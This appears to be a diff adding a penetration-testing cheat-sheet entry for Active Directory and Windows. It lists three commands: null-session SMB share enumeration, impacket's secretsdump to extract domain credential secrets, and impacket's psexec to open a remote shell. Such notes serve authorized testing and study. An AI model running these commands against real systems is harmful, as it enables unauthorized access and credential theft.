@@ -1,0 +1,10 @@
+% ad, windows
+
+# SMB — enumerate shares (null session)
+smbclient -L //<rhost>/ -N
+
+# impacket — dump domain secrets
+secretsdump.py <domain>/<user>:<password>@<rhost>
+
+# impacket — semi-interactive shell over SMB
+psexec.py <domain>/<user>:<password>@<rhost>
